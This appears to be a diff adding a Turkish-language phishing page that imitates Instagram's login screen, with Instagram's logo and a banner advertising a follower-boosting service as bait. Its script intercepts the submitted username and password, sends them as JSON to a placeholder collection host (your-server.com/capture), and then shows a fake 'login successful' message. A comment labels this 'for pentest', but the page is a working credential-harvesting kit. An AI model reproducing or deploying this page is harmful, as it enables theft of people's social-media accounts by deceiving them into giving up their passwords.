@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            background: white;
+            border: 1px solid #dbdbdb;
+            width: 100%;
+            max-width: 350px;
+            padding: 10px 0;
+        }
+
+        .instagram-logo {
+            text-align: center;
+            margin: 22px 0 12px;
+        }
+
+        .instagram-logo img {
+            width: 175px;
+        }
+
+        .form-container {
+            padding: 10px 40px;
+        }
+
+        .input-wrapper {
+            position: relative;
+            margin-bottom: 6px;
+        }
+
+        .input-wrapper input {
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            width: 100%;
+            padding: 9px 8px 7px 28px;
+            font-size: 12px;
+            height: 36px;
+        }
+
+        .input-wrapper input:focus {
+            outline: none;
+            border-color: #0095f6;
+            background-color: white;
+        }
+
+        .username-icon, .password-icon {
+            position: absolute;
+            left: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #8e8e8e;
+            font-size: 14px;
+        }
+
+        .login-btn {
+            width: 100%;
+            background: #0095f6;
+            border: none;
+            border-radius: 5px;
+            color: white;
+            font-weight: 600;
+            height: 30px;
+            margin: 8px 0;
+            cursor: pointer;
+            font-size: 14px;
+        }
+
+        .login-btn:hover {
+            background: #1877f2;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 40px;
+            color: #8e8e8e;
+            font-size: 13px;
+        }
+
+        .divider::before, .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+
+        .divider span {
+            padding: 0 24px;
+        }
+
+        .facebook-login {
+            text-align: center;
+            margin: 20px 40px;
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .forgot-password a {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+        }
+
+        .signup-section {
+            text-align: center;
+            margin: 23px 40px 35px;
+            padding: 20px 0;
+            border-top: 1px solid #dbdbdb;
+            background: #fafafa;
+            border-radius: 1px;
+        }
+
+        .signup-section a {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+
+        /* Takipçi emas */
+        .follower-stats {
+            background: linear-gradient(45deg, #f09433 0%,#e6683c 25%,#dc2743 50%,#cc2366 75%,#bc1888 100%);
+            color: white;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 12px;
+            text-align: center;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.2);
+        }
+
+        .stats-title {
+            font-size: 18px;
+            font-weight: 700;
+            margin-bottom: 15px;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.3);
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 15px;
+            margin-top: 10px;
+        }
+
+        .stat-item {
+            background: rgba(255,255,255,0.2);
+            padding: 12px;
+            border-radius: 8px;
+            backdrop-filter: blur(10px);
+        }
+
+        .stat-number {
+            font-size: 24px;
+            font-weight: 800;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .stat-label {
+            font-size: 11px;
+            opacity: 0.9;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+
+        @media (max-width: 450px) {
+            .container {
+                border: none;
+                max-width: none;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Instagram Logo -->
+        <div class="instagram-logo">
+            <img src="https://www.instagram.com/static/images/web/mobile_nav_type_logo.png/735145cfe0a4.png" alt="Instagram">
+        </div>
+
+        <!-- Takipçi emas -->
+        <div class="follower-stats pulse">
+            <div class="stats-title"> Takipçi Artrma Servisimiz Aktif! </div>
+            <div class="stats-grid">
+                <div class="stat-item">
+                    <span class="stat-number">100K+</span>
+                    <span class="stat-label">Gerçek Takipçi</span>
+                </div>
+                <div class="stat-item">
+                    <span class="stat-number">500K+</span>
+                    <span class="stat-label">Mutlu Müteri</span>
+                </div>
+                <div class="stat-item">
+                    <span class="stat-number">24/7</span>
+                    <span class="stat-label">Canl Destek</span>
+                </div>
+            </div>
+        </div>
+
+        <form class="form-container" id="loginForm" method="POST" action="">
+            <div class="input-wrapper">
+                <i class="fas fa-user username-icon"></i>
+                <input type="text" name="username" placeholder="Telefon numaras, kullanc ad veya e-posta" required>
+            </div>
+            <div class="input-wrapper">
+                <i class="fas fa-lock password-icon"></i>
+                <input type="password" name="password" placeholder="ifre" required>
+            </div>
+            <button type="submit" class="login-btn">Giri Yap</button>
+        </form>
+
+        <div class="divider">
+            <span>veya</span>
+        </div>
+
+        <div class="facebook-login">
+            <i class="fab fa-facebook-square" style="margin-right: 5px;"></i>
+            Facebook ile giri yap
+        </div>
+
+        <div class="forgot-password">
+            <a href="#">ifreni mi unuttun?</a>
+        </div>
+
+        <div class="signup-section">
+            Hesabn yok mu? <a href="#">Kaydol</a>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const formData = new FormData(this);
+            const data = Object.fromEntries(formData);
+            
+            // Burada veriyi yakala ve gönder (pentest için)
+            console.log('Captured credentials:', data);
+            
+            // Gerçek bir sunucuya POST istei gönder (örnek)
+            fetch('https://your-server.com/capture', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data)
+            }).then(response => {
+                console.log('Data sent successfully');
+                // Baarl giri animasyonu
+                alert('Giri baarl! Ho geldin.');
+            }).catch(error => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
